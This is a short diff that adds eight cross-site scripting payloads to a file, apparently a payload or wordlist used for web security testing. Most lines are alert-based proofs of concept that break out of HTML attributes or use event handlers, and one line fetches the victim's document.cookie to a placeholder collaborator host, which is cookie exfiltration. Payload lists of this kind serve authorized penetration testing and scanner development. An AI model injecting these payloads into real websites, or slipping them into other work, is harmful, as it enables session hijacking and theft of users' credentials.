@@ -1,0 +1,8 @@
+"><svg onload=alert(document.domain)>
+"><img src=x onerror=alert(document.domain)>
+'-alert(1)-'
+javascript:alert(1)
+<details open ontoggle=alert(1)>
+"><iframe srcdoc="<script>alert(1)</script>">
+<img src=x onerror=fetch('//COLLAB/?c='+document.cookie)>
+" autofocus onfocus=alert(1) x="
